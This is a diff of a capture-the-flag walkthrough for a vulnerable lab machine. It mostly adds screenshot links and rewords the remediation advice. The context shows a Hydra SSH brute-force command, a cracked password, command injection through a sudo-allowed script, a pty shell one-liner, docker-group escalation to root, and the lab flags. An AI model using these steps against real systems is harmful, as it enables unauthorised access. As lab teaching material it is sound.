@@ -90,6 +90,7 @@ cat information.txt
 
 This reveals a valid system username (`robin`) and a custom password wordlist (`p_lists.txt`).
 ![image alt](https://github.com/sharah02/Vulnerable-Machine-Bluemoon/blob/ea559d02e0ae3b14db27e3ec21d1f343c1845daa/Picture9.jpg)
+![image alt](https://github.com/sharah02/Vulnerable-Machine-Bluemoon/blob/c7fdae0898534e8a0f9231539981464a7cc1c801/Picture10.jpg)
 
 ### 2. SSH Brute-Force Attack
 We use **Hydra** to brute-force the SSH login for the user `robin` using `p_lists.txt`:
@@ -100,6 +101,7 @@ hydra -l robin -P p_lists.txt ssh://192.168.0.18
 * **Valid Credentials Found:**
   * **Username:** `robin`
   * **Password:** `k4rv3ndh4nh4ck3r`
+ ![image alt](https://github.com/sharah02/Vulnerable-Machine-Bluemoon/blob/c7fdae0898534e8a0f9231539981464a7cc1c801/Picture11.jpg)
 
 ### 3. SSH Login & User-1 Flag
 We connect to the target via SSH and retrieve the first flag from `robin`'s home directory:
@@ -110,11 +112,13 @@ whoami
 ls -al
 cat user1.txt
 ```
+![image alt](https://github.com/sharah02/Vulnerable-Machine-Bluemoon/blob/c7fdae0898534e8a0f9231539981464a7cc1c801/Picture12.jpg)
 * **Flag 1:** `Fl4g{u5er1r34ch3d5ucc355fully}`
+![image alt](https://github.com/sharah02/Vulnerable-Machine-Bluemoon/blob/c7fdae0898534e8a0f9231539981464a7cc1c801/Picture13.jpg)
 
 ---
 
-## 🚀 Phase 3: Privilege Escalation
+## Phase 3: Privilege Escalation
 
 ### 1. Horizontal Escalation (`robin` $\rightarrow$ `jerry`)
 Checking `sudo` permissions for `robin` reveals that we can execute a script owned by `jerry` without a password:
@@ -123,6 +127,7 @@ Checking `sudo` permissions for `robin` reveals that we can execute a script own
 sudo -l
 ```
 * **Output:** `(jerry) NOPASSWD: /home/robin/project/feedback.sh`
+![image alt](https://github.com/sharah02/Vulnerable-Machine-Bluemoon/blob/c7fdae0898534e8a0f9231539981464a7cc1c801/Picture14.jpg)
 
 Inspecting and running the script as `jerry` allows command injection when prompted for feedback. By inputting `/bin/bash`, we spawn a shell as `jerry`:
 
@@ -141,6 +146,7 @@ cat user2.txt
 python -c 'import pty; pty.spawn("/bin/bash")'
 ```
 * **Flag 2:** `Fl4g{Y0ur34ch3du53r25uc355ful1y}`
+![image alt](https://github.com/sharah02/Vulnerable-Machine-Bluemoon/blob/c7fdae0898534e8a0f9231539981464a7cc1c801/Picture15.jpg)
 
 ### 2. Vertical Escalation (`jerry` $\rightarrow$ `root`)
 Checking `jerry`'s group memberships reveals that `jerry` belongs to the `docker` group:
@@ -167,12 +173,14 @@ ls -al
 cat root.txt
 ```
 * **Root Flag:** `Fl4g{r00t-H4ckTh3P14n3t0nc34g41n}`
+![image alt](https://github.com/sharah02/Vulnerable-Machine-Bluemoon/blob/c7fdae0898534e8a0f9231539981464a7cc1c801/Picture16.jpg)
+![image alt](https://github.com/sharah02/Vulnerable-Machine-Bluemoon/blob/c7fdae0898534e8a0f9231539981464a7cc1c801/Picture17.jpg)
 
 ---
 
-## 🛡️ Security Takeaways & Remediation
+## Security Takeaways & Remediation
 
-1. **Avoid Hardcoded Credentials & Hidden Files:** Storing FTP credentials inside a QR code hidden on a web server leads to unauthorized access. Remove sensitive files from web directories.
-2. **Enforce Strong Password Policies:** The user `robin` used a weak password present in a wordlist. Implement strong password complexity and fail2ban/rate-limiting on SSH.
-3. **Sanitize Script Inputs:** `feedback.sh` executed user input directly without sanitization, allowing arbitrary shell execution (`/bin/bash`). Always validate inputs in privileged scripts.
-4. **Restrict Docker Group Access:** Membership in the `docker` group is equivalent to `root` privileges. Only grant Docker permissions to fully trusted administrators.
+1. **Avoid Hardcoded Credentials & Hidden Files:** Using FTP credentials in a QR code that is kept on a web server results in an unauthorized access to the website. Remove any sensitive files that may be found in the web directories.
+2. **Enforce Strong Password Policies:** The user `robin` had a weak password that was found in a wordlist. Enforce strong password policy and rate-limited SSH.
+3. **Sanitize Script Inputs:** The script `feedback.sh` ran user input without sanitizing it and thus, allowed for execution of arbitrary shell commands (`/bin/bash`).
+4. **Restrict Docker Group Access:** Users in `docker` group have root-level access. Give Docker access to only fully-trusted administrators.
